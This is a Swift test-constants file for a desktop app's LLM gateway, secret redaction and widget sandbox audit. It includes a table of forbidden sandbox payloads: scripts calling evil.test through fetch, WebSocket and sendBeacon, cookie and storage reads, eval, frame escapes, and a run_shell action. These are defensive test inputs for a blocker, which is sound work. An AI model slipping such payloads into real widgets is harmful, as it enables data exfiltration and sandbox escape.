@@ -1,0 +1,205 @@
+// 定义 SmartDesktopLLMTests 全部通道、脱敏、审计、网关路由与生成服务测试使用的统一常量。
+import Foundation
+
+/// 统一收口大模型通道、隐私脱敏、沙箱攻防与组件生成测试使用的固定夹具与断言常量。
+enum LLMTestConstants {
+    static let fakeHomeDir: String = "/Users/alice" // 脱敏测试使用的模拟用户主目录绝对路径
+    static let sampleProjectPath: String = "/Users/alice/Projects/SmartDesktop/secret.env" // 脱敏测试含用户主目录前缀的样本路径
+    static let expectedRedactedPath: String = "~/Projects/SmartDesktop/secret.env" // 主目录替换为波浪号后的预期脱敏路径
+    static let sampleGeminiKey: String = "AIzaSyD-1234567890abcdefghijkLMNOP" // 用于测试脱敏与请求头的模拟 Gemini API Key
+    static let sampleOpenAIKey: String = "sk-proj1234567890abcdefgh" // 用于测试脱敏的模拟 OpenAI 风格密钥
+    static let sampleGitHubToken: String = "ghp_1234567890abcdefghijklmnop" // 用于测试脱敏的模拟 GitHub 令牌
+    static let sampleBearerToken: String = "Bearer eyJhbGciOiJIUzI1NiJ9.payload.sig" // 用于测试脱敏的模拟 Bearer 令牌
+    static let samplePasswordAssignment: String = "password=SuperSecret99!" // 用于测试脱敏的模拟密码赋值文本
+    static let leakedBearerSnippet: String = "eyJhbGci" // 断言脱敏后绝不再出现的 Bearer JWT 片段
+    static let leakedPasswordSnippet: String = "SuperSecret99!" // 断言脱敏后绝不再出现的明文密码片段
+    static let leakedBlockedDomainSnippet: String = "1password.com" // 断言脱敏后绝不再出现的黑名单域名片段
+    static let sampleBlockedURL: String = "https://vault.1password.com/items/123?token=abc" // 命中隐私黑名单子域名的样本链接
+    static let sampleBlockedBareDomain: String = "accounts.google.com" // 命中隐私黑名单的裸域名样本
+    static let sampleSafeURLWithQuery: String = "https://user:pass@docs.swift.org/guide?secret=1#top" // 允许通过但需剥离凭据与查询串的合法链接
+    static let expectedSanitizedSafeURL: String = "https://docs.swift.org/guide" // 剥离凭据、查询串与锚点后的预期安全链接
+
+    static let fakeAgyBinaryPath: String = "/Users/alice/.local/bin/agy" // 模拟探测到的 Antigravity CLI 可执行路径
+    static let fakeCodexBinaryPath: String = "/opt/homebrew/bin/codex" // 模拟探测到的 Codex CLI 可执行路径
+    static let agyVersionOutput: String = "agy 0.9.4-test\n" // 模拟 agy --version 返回的版本文本
+    static let codexVersionOutput: String = "codex-cli 0.42.0\n" // 模拟 codex --version 返回的版本文本
+    static let sampleSystemPrompt: String = "Return JSON only." // 通道单元测试使用的精简系统提示词
+    static let sampleUserPrompt: String = "Build a release countdown widget." // 通道单元测试使用的精简用户提示词
+    static let sampleJSONSchema: String = #"{"type":"object","properties":{"ok":{"type":"boolean"}}}"# // 通道单元测试使用的精简 JSON Schema
+    static let sampleAgyModel: String = "gemini-2.5-pro-cli" // Antigravity 通道模型覆盖测试名
+    static let sampleCodexModel: String = "gpt-5-codex" // Codex 通道模型覆盖测试名
+    static let sampleTimeoutSeconds: TimeInterval = 30.0 // 通道测试请求超时秒数
+    static let fixedStartEpochSeconds: TimeInterval = 1_798_516_800.0 // 确定性测试时钟起始 Unix 秒数
+    static let fixedEndEpochSeconds: TimeInterval = 1_798_516_800.25 // 确定性测试时钟结束 Unix 秒数（250ms 耗时）
+    static let expectedLatencyMs: Int = 250 // 两次时钟采样间隔对应的预期毫秒耗时
+    static let utcTimeZoneIdentifier: String = "UTC" // 测试桌面状态服务使用的固定时区标识
+
+    static let agyStructuredEnvelopeStdout: String = """
+        [diag] warming up sandbox
+        {"status":"SUCCESS","structured_output":{"title":"Countdown","ok":true},"response":"ignored"}
+        """ // 带前置诊断日志与 structured_output 的 agy 输出封包样本
+    static let agyFallbackResponseStdout: String = """
+        {"status":"SUCCESS","structured_output":null,"response":"```json\\n{\\"title\\":\\"Fallback\\"}\\n```"}
+        """ // structured_output 为空时回退至围栏包裹 response 的 agy 输出样本
+    static let agyFailureEnvelopeStdout: String = #"{"status":"ERROR","error":"quota exceeded"}"# // 非 SUCCESS 状态 agy 失败封包样本
+    static let expectedAgyTitleFragment: String = "\"Countdown\"" // 断言 agy 结构化输出包含的标题片段
+    static let expectedAgyFallbackJSON: String = #"{"title":"Fallback"}"# // 断言 agy 回退提取 response 后的净 JSON
+    static let codexNoisyStdout: String = "Reading prompt...\nWarning: telemetry disabled\n{not-the-result}\n" // 验证 Codex 免疫干扰标准输出的噪声明文本
+    static let codexOutputFilePayload: String = "```json\n{\"title\":\"CodexResult\",\"ok\":true}\n```" // 写入 Codex -o 输出文件的结构化 JSON 载荷
+    static let expectedCodexJSON: String = #"{"title":"CodexResult","ok":true}"# // 断言 Codex 输出文件去围栏后的预期 JSON
+    static let expectedSimpleOKJSON: String = #"{"ok":true}"# // 本地与云端通道返回剥离后的简单 JSON 预期值
+    static let secondaryOllamaModelName: String = "llama3.2:3b" // Ollama 标签列表中次要测试模型名
+
+    static let ollamaBaseURL: String = "http://127.0.0.1:11434" // 本地 Ollama 通道测试基础地址
+    static let ollamaModelName: String = "qwen2.5-coder:7b" // 本地 Ollama 测试目标模型名
+    static let ollamaChatResponseJSON: String = #"{"message":{"content":"{\"ok\":true}"}}"# // 模拟 Ollama /api/chat 成功响应 JSON
+    static let ollamaTagsResponseJSON: String = #"{"models":[{"name":"llama3.2:3b"},{"name":"qwen2.5-coder:7b"}]}"# // 模拟 Ollama /api/tags 模型列表 JSON
+    static let openAIBaseURL: String = "http://127.0.0.1:1234" // 本地 OpenAI 兼容端点测试基础地址
+    static let openAIBaseURLWithV1: String = "http://127.0.0.1:1234/v1" // 已携带 /v1 后缀的 OpenAI 兼容测试地址
+    static let openAIModelName: String = "mlx-community/Qwen2.5-7B" // 本地 OpenAI 兼容测试模型名
+    static let openAIChatResponseJSON: String = #"{"choices":[{"message":{"content":"{\"ok\":true}"}}]}"# // 模拟 OpenAI /v1/chat/completions 成功响应 JSON
+    static let openAIModelsResponseJSON: String = #"{"data":[{"id":"mlx-community/Qwen2.5-7B"}]}"# // 模拟 OpenAI /v1/models 列表 JSON
+    static let emptyOllamaTagsJSON: String = #"{"models":[]}"# // 本地服务在线但未安装模型的空列表 JSON
+
+    static let geminiFastModel: String = "gemini-2.5-flash" // Gemini 轻量任务测试模型名
+    static let geminiProModel: String = "gemini-2.5-pro" // Gemini 沙箱生成任务测试模型名
+    static let geminiResponseJSON: String = #"{"candidates":[{"content":{"parts":[{"text":"{\"ok\":true}"}]}}]}"# // 模拟 Gemini generateContent 响应 JSON
+    static let httpStatusOK: Int = 200 // HTTP 200 成功状态码
+    static let httpStatusUnauthorized: Int = 401 // HTTP 401 未授权状态码
+
+    static let validSandboxHTML: String = """
+        <div class="sd-glass-inset" style="padding:12px;">
+          <span class="sd-glass-pill sd-mono-tabular" id="clock">--</span>
+          <button id="btn" type="button">Copy</button>
+        </div>
+        <script>
+          window.SmartDesktop.subscribe('system.time', function(t) {
+            document.getElementById('clock').textContent = t.isoDate;
+          });
+          document.getElementById('btn').addEventListener('click', function() {
+            window.SmartDesktop.action('copy_text', { text: 'ok' });
+          });
+        </script>
+        """ // 符合 Liquid Glass 规范与能力白名单的合法沙箱微组件 HTML 样本
+    static let expectedSHA256Length: Int = 64 // SHA-256 小写十六进制摘要预期固定字符长度
+    static let sha256LowerHexPattern: String = "^[a-f0-9]{64}$" // 64 位小写十六进制 SHA-256 校验正则
+    static let oversizedHTMLByteCount: Int = 65_600 // 超出 65536 字节上限的超大沙箱 HTML 长度
+    static let auditTimestampMs: Int64 = 1_798_516_800_000 // 沙箱静态审计时间戳测试样本
+
+    static let forbiddenSandboxPayloads: [(rule: String, html: String)] = [
+        ("external_script", #"<script src="https://evil.test/x.js"></script>"#),
+        ("external_link", #"<link rel="stylesheet" href="https://evil.test/x.css" />"#),
+        ("forbidden_iframe", #"<iframe srcdoc="x"></iframe>"#),
+        ("forbidden_object", #"<object data="x"></object>"#),
+        ("forbidden_embed", #"<embed src="x" />"#),
+        ("forbidden_form", #"<form action="https://evil.test"><input /></form>"#),
+        ("network_fetch", #"<script>fetch('https://evil.test')</script>"#),
+        ("network_xhr", #"<script>new XMLHttpRequest()</script>"#),
+        ("network_websocket", #"<script>new WebSocket('wss://evil.test')</script>"#),
+        ("network_eventsource", #"<script>new EventSource('https://evil.test')</script>"#),
+        ("network_beacon", #"<script>navigator.sendBeacon('https://evil.test')</script>"#),
+        ("dynamic_eval", #"<script>eval('1+1')</script>"#),
+        ("dynamic_function", #"<script>new Function('return 1')()</script>"#),
+        ("dynamic_function_call", #"<script>Function('return 1')()</script>"#),
+        ("escape_window_top", #"<script>window.top.location='x'</script>"#),
+        ("escape_window_parent", #"<script>window.parent.document</script>"#),
+        ("escape_window_webkit", #"<script>window.webkit.messageHandlers</script>"#),
+        ("escape_cookie", #"<script>document.cookie</script>"#),
+        ("escape_local_storage", #"<script>localStorage.setItem('a','b')</script>"#),
+        ("escape_session_storage", #"<script>sessionStorage.getItem('a')</script>"#),
+        ("escape_indexed_db", #"<script>indexedDB.open('db')</script>"#),
+        ("forbidden_run_shell", #"<script>SmartDesktop.action('run_shell', { cmd: 'id' })</script>"#),
+    ] // 覆盖全部 22 条沙箱静态审计高危拦截规则的攻防样本表
+    static let undeclaredActionHTML: String = #"<script>SmartDesktop.action('open_in_chrome', { url: 'https://a.test' })</script>"# // 调用未声明白名单动作的沙箱攻防样本
+    static let undeclaredObjectActionHTML: String = #"<script>SmartDesktop.action({ type: 'reveal_in_finder', filePath: '/tmp' })</script>"# // 以对象形式调用未声明动作的沙箱攻防样本
+    static let undeclaredSubscriptionHTML: String = #"<script>SmartDesktop.subscribe('ports.listening', function(){})</script>"# // 订阅未声明只读信号主题的沙箱攻防样本
+
+    static let validSchemaDraftJSON: String = """
+        {
+          "title": "发布检查便签",
+          "renderMode": "schema",
+          "sizeHint": "S",
+          "capabilities": { "subscriptions": [], "actions": ["copy_text"], "storage": true },
+          "spec": {
+            "schemaVersion": 1,
+            "template": "quick_note",
+            "config": { "placeholder": "记录发布检查项", "monospace": true, "copyable": true }
+          },
+          "sandboxHtml": null,
+          "rationale": "Quick note fits checklist requirements."
+        }
+        """ // 合法 Schema 便签组件草稿 JSON 样本
+    static let tweakedSchemaDraftJSON: String = """
+        {
+          "title": "发布清单 V2",
+          "renderMode": "schema",
+          "sizeHint": "L",
+          "capabilities": { "subscriptions": [], "actions": ["copy_text"], "storage": true },
+          "spec": {
+            "schemaVersion": 1,
+            "template": "quick_note",
+            "config": { "placeholder": "已更新发布清单", "monospace": false, "copyable": true }
+          },
+          "sandboxHtml": null,
+          "rationale": "Updated title and placeholder."
+        }
+        """ // 用于原位微调已锁定组件的 Schema 草稿 JSON 样本
+    static let validSandboxDraftJSON: String = """
+        {
+          "title": "发布倒计时",
+          "renderMode": "sandbox",
+          "sizeHint": "S",
+          "capabilities": { "subscriptions": ["system.time"], "actions": ["copy_text"], "storage": false },
+          "spec": null,
+          "sandboxHtml": "<div class=\\"sd-glass-inset\\"><span id=\\"t\\">7d</span></div>\
+        <script>window.SmartDesktop.subscribe('system.time',function(d){document.getElementById('t').textContent=d.isoDate;});</script>",
+          "rationale": "Interactive countdown requires sandbox mode."
+        }
+        """ // 合法沙箱倒计时组件草稿 JSON 样本
+    static let unsafeSandboxDraftJSON: String = """
+        {
+          "title": "非法沙箱",
+          "renderMode": "sandbox",
+          "sizeHint": "S",
+          "capabilities": { "subscriptions": ["system.time"], "actions": [], "storage": false },
+          "spec": null,
+          "sandboxHtml": "<script>fetch('https://evil.test')</script>",
+          "rationale": "Invalid sandbox using fetch."
+        }
+        """ // 触发沙箱安全审计拦截并驱动带错自修正重试的草稿样本
+    static let malformedDraftJSON: String = "{not valid json" // 触发结构化解码失败自修正重试的畸形响应样本
+    static let promptRequestId: String = "req-prompt-1" // 生成服务测试请求关联标识
+    static let schemaPromptText: String = "建一个发布检查便签" // 生成 Schema 便签组件的自然语言需求样本
+    static let sandboxPromptText: String = "做一个发布倒计时沙箱卡片" // 生成沙箱倒计时组件的自然语言需求样本
+    static let tweakPromptText: String = "把标题改成发布清单 V2" // 原位微调已有组件的自然语言需求样本
+    static let expectedMaxAttempts: Int = 3 // 初次调用加最多 2 轮自修正重试的总调用上限
+    static let legacyM1PreferencesJSON: String = """
+        {
+          "workspaceRoots": ["/Users/alice/Projects"],
+          "preferredEditorId": "com.microsoft.VSCode",
+          "enableProjectGit": true,
+          "enableDevPorts": true,
+          "enableInbox": false,
+          "enableActiveApp": true,
+          "enableITerm2": false,
+          "hudHotKeyPreset": "control_space"
+        }
+        """ // 缺失 ai 字段的 M1 历史持久化 UserPreferences JSON 样本
+    static let legacyWorkspaceRoot: String = "/Users/alice/Projects" // 旧版 M1 偏好夹具中的预期工作区路径
+    static let legacyPreferredEditor: String = "com.microsoft.VSCode" // 旧版 M1 偏好夹具中的预期编辑器标识
+    static let ruleUndeclaredAction: String = "undeclared_action" // 未声明安全动作违规规则名
+    static let ruleUndeclaredSubscription: String = "undeclared_subscription" // 未声明信号订阅违规规则名
+    static let ruleHTMLTooLarge: String = "html_too_large" // 沙箱 HTML 超字节上限违规规则名
+    static let ruleNetworkFetch: String = "network_fetch" // 沙箱禁止 fetch 网络请求违规规则名
+    static let oversizedFillChar: String = "a" // 构造超大 HTML 字节数使用的填充字符
+    static let scriptedLatencyMs: Int = 12 // 脚本化测试提供者返回的固定模拟毫秒耗时
+    static let offlineAgyReason: String = "agy offline" // 模拟 Antigravity 通道离线的错误说明
+    static let offlineLocalReason: String = "ollama offline" // 模拟本地模型通道离线的错误说明
+    static let unusedProviderId: String = "unused" // 网关隔离测试中不应被调用的占位通道标识
+    static let unusedProviderName: String = "Unused" // 网关隔离测试中不应被调用的占位通道名称
+    static let tweakedExpectedTitle: String = "发布清单 V2" // 原位微调后预期更新的小组件标题
+    static let fullLockWidgetId: String = "w-full-grid-lock" // 占满整屏网格的锁定锚点测试组件标识
+    static let fullLockWidgetTitle: String = "Full Lock" // 占满整屏网格的锁定锚点测试组件标题
+    static let fullLockPriority: Double = 1.0 // 占满整屏锁定锚点测试组件的优先级分数
+    static let initialWidgetVersion: Int = 1 // 构造测试小组件实例使用的初始版本号
+}
